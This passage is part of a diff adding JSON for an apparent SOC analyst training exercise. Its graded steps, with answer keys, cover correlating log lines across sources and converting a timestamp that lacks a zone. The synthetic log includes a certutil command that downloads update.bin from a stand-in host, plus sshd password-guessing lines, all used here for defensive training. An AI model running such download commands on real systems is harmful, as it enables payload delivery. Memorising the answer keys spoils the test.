+            "q": "Practise on four lines labelled P1 to P4. Three describe one activity seen by three different systems. Tick them.",
+            "data": {
+              "type": "log",
+              "title": "Practice lines",
+              "lines": [
+                "P1 10:02:11 proxy m.lee GET cdn.ex",
+                "P2 10:07:40 proxy m.lee GET cdn.ex",
+                "P3 10:02:10 mail m.lee opened link",
+                "P4 10:02:12 edr m.lee curl cdn.ex"
+              ]
+            },
+            "opt": [
+              "P1",
+              "P2",
+              "P3",
+              "P4"
+            ],
+            "key": [
+              0,
+              2,
+              3
+            ],
+            "yes": "P1, P3 and P4 read as one action from three systems. P2 is the same account asking again five minutes later, so it is a separate request.",
+            "no": "Compare the lines with one another. One group has three different systems telling one story, and one line belongs to a different story."
+          }
+        }
+      },
+      {
+        "n": 7,
+        "kind": "multi",
+        "t": "Tick every join key that really links all three of the lines you chose.",
+        "pts": 10,
+        "data": [
+          {
+            "type": "log",
+            "title": "bridge-logs-20.txt",
+            "lines": [
+              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
+              "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
+              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
+              "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
+            ]
+          },
+          {
+            "type": "text",
+            "title": "Layout notes",
+            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the Bahrain branch proxy, which logs in local time (+0300). The other proxy lines come from the head-office proxy, which logs UTC."
+          },
+          {
+            "type": "text",
+            "title": "Asset list",
+            "md": "| Host | IP address | Main user |\n|---|---|---|\n| CT-WS-0231 | 10.4.7.52 | j.rashid |\n| CT-JUMP-01 | 10.4.7.20 | shared |\n| CT-FS-02 | 10.4.3.40 | none |"
+          }
+        ],
+        "opt": [
+          "The same user name, j.rashid, in all three lines",
+          "The workstation: the asset list ties 10.4.7.52 in the proxy line to CT-WS-0231 in the other two",
+          "The same process ID in all three lines",
+          "Times within two seconds of each other",
+          "The file update.bin in the command lines and in the requested URL",
+          "The same event ID in all three lines",
+          "The save path C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin in all three lines"
+        ],
+        "ans": [
+          0,
+          1,
+          3,
+          4
+        ],
+        "why": "The user, the host (through the asset list), the time and the file name appear in all three. The process ID joins only the two endpoint lines (0x1a2c in hex is 6700), because the proxy knows nothing about processes. The save path is the same story: both command lines carry it, but the proxy sees the URL that was requested, not where the file was written. The event IDs differ on purpose (4688, 1, and none in the proxy line); that is why you needed three sources.",
+        "o": "Done when: every key you ticked is present in all three lines, and none is present in only two.",
+        "help": {
+          "why": "A join is only as good as its keys. A key that links two lines out of three leaves the third unproven.",
+          "h1": "Test each key against all three lines, one line at a time. Some values are written in different forms.",
+          "h3": "For each option, look for that value in the first line, then the second, then the third. A value may be written in a slightly different form in one line. Tick the key only if all three lines carry it."
+        },
+        "src": [
+          {
+            "k": "read",
+            "sec": "Concepts",
+            "find": "the two context fields: source and identifiers"
+          },
+          {
+            "k": "data",
+            "block": 0,
+            "find": "the fields each of your three lines carries"
+          },
+          {
+            "k": "data",
+            "block": 2,
+            "find": "the reference table of hosts"
+          }
+        ],
+        "how": {
+          "work": "At work, an L1 analyst does this before writing that several lines are one event: each key is tested against every line, because a key that holds for two of three proves nothing about the third.",
+          "job": "Tick every join key that holds in all three of the lines you chose.",
+          "cards": [
+            {
+              "k": "do",
+              "x": "You will test seven possible join keys against the three lines you chose and tick the ones that hold in all three.\nAt the end you can say exactly why those lines are one event."
+            },
+            {
+              "k": "where",
+              "x": "If you missed any of the three lines, the Why note of the last step names them.\nPut the three side by side and read each one for what it carries.",
+              "on": "data:0"
+            },
+            {
+              "k": "where",
+              "x": "`Asset list` is a reference table with one row for each host.\nIt sits beside the log and is part of this step's evidence.\nRead every row of it before you answer.",
+              "on": "data:2"
+            },
+            {
+              "k": "example",
+              "x": "Invented: two lines about one parcel. One writes the weight as '2.5 kg', the other as '2500 g'.\nWrite both in one unit before you say whether the weight is the same in both.\nPut values into one form before you decide whether a key holds."
+            },
+            {
+              "k": "you",
+              "x": "Take the options one at a time. For each, look for the value in the first line, then the second, then the third.\nTick it only if all three lines carry it, and leave it unticked if it holds in two."
+            },
+            {
+              "k": "check",
+              "x": "There may be several right keys. Each right tick earns an equal share and each wrong tick cancels a right one. The step counts as right only when your ticks match exactly, so a key that holds in two lines out of three stays unticked."
+            }
+          ],
+          "try": {
+            "kind": "multi",
+            "q": "Practise on three lines about one action, from three systems. Tick every join key that holds in all three.",
+            "data": {
+              "type": "log",
+              "title": "Three lines about one action",
+              "lines": [
+                "P1 vpn 14:30:05 J.PARK s=7d3a",
+                "P2 app 14:30:49 j.park s=7d3a",
+                "P3 db 14:31:30 j.park s=7d3a"
+              ]
+            },
+            "opt": [
+              "Clock times that fall within one second of one another",
+              "The same account in all three lines",
+              "The same system name at the start of all three lines",
+              "The same session code, 7d3a, in all three lines"
+            ],
+            "key": [
+              1,
+              3
+            ],
+            "yes": "The account holds in all three lines: a capital letter is only wrapping. The session code 7d3a is in each line too. The times are up to 85 seconds apart, and each line starts with a different system name.",
+            "no": "Look for each key in the first line, then the second, then the third. A key holds only if every line carries it, even when one line writes it a little differently."
+          }
+        }
+      },
+      {
+        "n": 8,
+        "kind": "pick",
+        "t": "One line records its time in a way you cannot safely sort or compare. Pick it.",
+        "pts": 8,
+        "data": [
+          {
+            "type": "log",
+            "title": "bridge-logs-20.txt",
+            "lines": [
+              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
+              "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
+              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
+              "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
+            ]
+          }
+        ],
+        "opt": [
+          "Line 2",
+          "Line 6",
+          "Line 15",
+          "Line 18",
+          "Line 19",
+          "Line 20"
+        ],
+        "ans": 2,
+        "why": "Line 15 gives 2026-07-29 05:14:31 with no Z, no offset and no word UTC, while its neighbours all say UTC. Line 18 looks odd too but states +0300, so it can be converted with no guessing.",
+        "o": "Done when: you have picked the line whose time gives you no way to know its zone.",
+        "help": {
+          "why": "A time with no zone can be hours out. Sort it with the others and you build a false timeline.",
+          "h1": "An unusual time is not the problem. A time that does not say what it is measured against is.",
+          "h3": "Go through the options and find the zone marker in each line. Any line that states its zone, even an odd one, can be converted. Pick the one that states nothing."
+        },
+        "src": [
+          {
+            "k": "read",
+            "sec": "Common failure modes",
+            "find": "the failure about trusting a timestamp"
+          },
+          {
+            "k": "data",
+            "block": 0,
+            "find": "the whole timestamp of each line"
+          }
+        ],
+        "how": {
+          "work": "At work, an L1 analyst does this before sorting any timeline: they check that every timestamp says which clock it is measured against, and set aside any that does not.",
+          "job": "Pick the line whose time you cannot safely sort or compare with the rest.",
+          "cards": [
+            {
+              "k": "do",
+              "x": "You will pick the one line whose time cannot be safely sorted or compared with the rest.\nAt the end you know which line needs an outside fact before it can go into a timeline."
+            },
+            {
+              "k": "where",
+              "x": "In `bridge-logs-20.txt`, read the timestamp of each line the options name.\nRead each one from its first character to its last.",
+              "on": "data:0"
+            },
+            {
+              "k": "where",
+              "x": "Find the paragraph that opens `Timestamps deserve paranoia`.\nRead it in full, to its last sentence.",
+              "on": "reading:Concepts"
+            },
+            {
+              "k": "example",
+              "x": "Two invented lines from another system: '1772410200 app03 job started' and '03/02/2026 10:15 app04 job started'.\nThe first is a count of seconds from a fixed moment, so it can be placed exactly.\nThe second could be 3 February or 2 March, so it cannot be placed until you know the date order."
+            },
+            {
+              "k": "you",
+              "x": "Go down the options. For each, open the line and note what, if anything, says what its time is measured against.\nPick the line you could not place on a timeline without an outside fact."
+            }
+          ],
+          "try": {
+            "kind": "pick",
+            "q": "Practise on another log: four lines from one mail server. Which line's time would you set aside before building a timeline?",
+            "opt": [
+              "2026-09-02T09:21:01+02:00 mail-02 postfix/smtpd[411]: connect from unknown[198.51.100.9]",
+              "Sep  2 09:20:44 mail-02 postfix/smtpd[412]: connect from unknown[198.51.100.9]",
+              "2026-09-02 09:21:15Z mail-02 postfix/smtpd[413]: connect from unknown[198.51.100.9]",
+              "Wed, 02 Sep 2026 09:21:30 GMT mail-02 postfix/smtpd[414]: connect from unknown[198.51.100.9]"
+            ],
+            "key": 1,
+            "yes": "The second line gives a month, a day and a time, with no year and no zone, so nothing says what it is measured against. The other three each state a zone or an offset and can be converted.",
+            "no": "For each line, find what, if anything, follows the time to say what it is measured against. The line with nothing there is the one you cannot place."
+          }
+        }
+      },
+      {
+        "n": 9,
+        "kind": "pick",
+        "t": "What UTC time does the line without a zone record?",
+        "pts": 7,
+        "data": [
+          {
+            "type": "log",
+            "title": "bridge-logs-20.txt",
+            "lines": [
+              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
+              "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
+              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
+              "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
+            ]
+          },
+          {
+            "type": "text",
+            "title": "Server note",
+            "md": "build-02 is in the Bahrain office. Its clock is set to local time, which is UTC+3 all year. Its plain log file writes that local time as it is, with no zone. Its exported journal lines convert each time to UTC first."
+          }
+        ],
+        "opt": [
+          "02:14:31 UTC",
+          "05:14:31 UTC",
+          "08:14:31 UTC",
+          "It cannot be worked out"
+        ],
+        "ans": 0,
+        "why": "build-02's clock is local time, UTC+3, so it is three hours ahead of UTC, and its plain log file writes that time with no zone: 05:14:31 local is 02:14:31 UTC. That puts it between lines 14 and 16 on the UTC timeline. 05:14:31 UTC treats a local time as if it were UTC, and 08:14:31 UTC adds the three hours instead of taking them away. It can be worked out only because the server note exists, so record the note in the ticket.",
+        "o": "Done when: you have converted the unmarked time to UTC using what is known about the server's clock.",
+        "help": {
+          "why": "Once you know how a host keeps time, an ambiguous line becomes usable. The fact you relied on belongs in the ticket.",
+          "h1": "The line itself cannot answer this. Something else in the step can.",
+          "h3": "Read the server note to learn which clock the host uses and how far it is from UTC. Apply that difference to the logged time, in the right direction. Check the result against the neighbouring lines: does it now sit in order?"
+        },
+        "src": [
+          {
+            "k": "read",
+            "sec": "Concepts",
+            "find": "the rule on recording both timezone forms"
+          },
+          {
+            "k": "data",
+            "block": 1,
+            "find": "the server's clock setting and its offset"
+          }
+        ],
+        "how": {
+          "work": "At work, an L1 analyst does this when a host logs in local time: they find out how that host's clock is set, convert the line to UTC, and note in the ticket what they relied on.",
+          "job": "Pick the UTC time that the line without a zone records.",
+          "cards": [
+            {
+              "k": "do",
+              "x": "You will convert the time of the line you found in the last step to UTC.\nAt the end that line can take its place on the timeline with the other nineteen."
+            },
+            {
+              "k": "where",
+              "x": "`Server note` is a short text about the server that wrote the line.\nIt sits beside the log and is part of this step's evidence.\nRead all of it.",
+              "on": "data:1"
+            },
+            {
+              "k": "example",
+              "x": "An invented server, app02, keeps its clock on UTC-5 and logs '21:10:00' with no zone.\nUTC-5 means the clock is five hours behind UTC, so you add five: 02:10:00 UTC, on the next day."
+            },
+            {
+              "k": "you",
+              "x": "Read the `Server note` first and decide the direction: is this clock ahead of UTC or behind it?\nApply the difference to the logged time.\nPick the option that matches, and keep the fact you relied on for your ticket."
+            }
+          ],
+          "try": {
+            "kind": "pick",
+            "q": "Practise on another server: an app server keeps its clock on UTC-3:30 and logs 14:10:00 with no zone. What UTC time does that line record?",
+            "opt": [
+              "17:10:00 UTC on the same day",
+              "17:40:00 UTC on the previous day",
+              "17:40:00 UTC on the same day",
+              "18:10:00 UTC on the same day"
+            ],
+            "key": 2,
+            "yes": "UTC-3:30 is three and a half hours behind UTC, so the clock reads earlier than UTC. 14:10 plus 3 hours 30 minutes is 17:40, still on the same day.",
+            "no": "Work out which way this clock differs from UTC and by exactly how much, including the half hour. Then check whether the result stays on the same day."
+          }
+        }
+      }
+    ]
+  },
+  "written": [
+    "bridge-logs-20.txt: the source names the file and its five formats but supplies no lines; 20 lines written for CloudTech (j.rashid and sshd[8812] from the cold open, date 2026-07-29 as in the chapter, 10.4.2.17 as in the chapter), external hosts in 192.0.2.0/24, 198.51.100.0/24 and 203.0.113.0/24, domains under .example. One extra proxy line format and two CloudTrail failures were added so outcomes differ.",
+    "The triplet is lines 11, 12 and 13 (a certutil download: Windows 4688, Sysmon 1, squid proxy). Lines 8 and 9 are a deliberate two-source decoy. The process ID joins only two of the three (0x1a2c = 6700).",
+    "The timestamp trap is line 15 (sshd, no zone); line 18 is a decoy that states +0300. The 'build-02 is on UTC+3' server note is written to make the trap answerable.",
+    "Task 1 (parse all 20 lines, 3 points per line) became four fill steps of five lines each, one element per step (actor, object, outcome, UTC time) over different lines; the platform checks a sample of 20 cells, not the full 100, and action is not asked because it has no single typed answer.",
+    "Task 2 became two multi steps (which lines, which join keys); task 3 two picks (which line, what UTC time). Nobody reads the parsing table.",
+    "Desk build (15 Dec 2026): step 1 was read-and-tick and is now a checked fill (how many of the twenty lines each of the five systems wrote), worth 5 points taken from step 4 (15 to 10); both sit under 'Correct parsing', so the rubric is unchanged. Step 7's option 'The same log source' was replaced by a save-path key that holds in two lines of three. Accepted forms were widened on steps 3, 4 and 5, the 'why' notes of steps 2, 3, 5, 6, 7 and 9 now name the tempting wrong answer, and every step has a 'Show me how' guide.",
+    "Guide content (batch 3, 22 Dec 2026): every step rewritten in the points, chips, job and practice-item shape; practice fills use other formats (VPN, Entra ID, sudo, file-server, resolver lines) and other fields. No person has reviewed it.",
+    "Guide content (batch 3, round 1 fixes, 22 Dec 2026): step 4's practice now asks for went through or stopped on a firewall line and a mail-server line; step 6's cards no longer name the keys that join the lines; 'Practise on' in steps 1 to 7. No person has reviewed it.",
+    "Guide content (batch 3, round 2 fixes, 22 Dec 2026): practice of step 1 cut to four short lines; steps 4, 6, 7, 8 and 9 practices rebuilt with other words, keys and a different clock direction; step 5 example is a named zone; step 6 cards describe the goal without naming the join; step 8 reading card points at the paragraph by its opening words. No person has reviewed it.",
+    "Guide content (batch 3, round 3 fixes, 23 Dec 2026): specialist error fixed in the server note and the step 9 note (build-02's plain log file keeps local time, UTC+3, with no zone; its exported journal lines are converted to UTC, which is why L02, L06 and L19 say +00:00; no line, key or option changed). Open verifier findings fixed in steps 1 to 7. Every guide re-read: where cards no longer name the join, the column, the trap or the neighbouring lines; step 1 practice moved to a mail, name-server and address-server log; step 2, 4 and 8 examples rewritten on other material; step 7 practice rebuilt (account held despite a domain in front, ticket missing from one line); step 9 neighbour-line card and check removed; Read first lines and two third-level hints softened where they named the answer. No person has reviewed it.",
+    "Repair round (23 Dec 2026): Layout notes (steps 1 to 7) now say L18 was written by the Bahrain branch proxy, which logs local time (+0300), and the other proxy lines come from the head-office proxy (UTC); no answer changes. Step 6 and 7 hints and Read first lines no longer name the decoy or the join; step 6 practice decoy is now the same account five minutes later; step 7 practice rebuilt (account in another case, a session code, times far apart). The Client Service Desk message options were evened in length and the right one now says the raw lines must be checked rather than that they show it ran. No question, key, option order, points or step changed. Written by the platform; not reviewed by a practising SOC analyst."
+  ]
+}
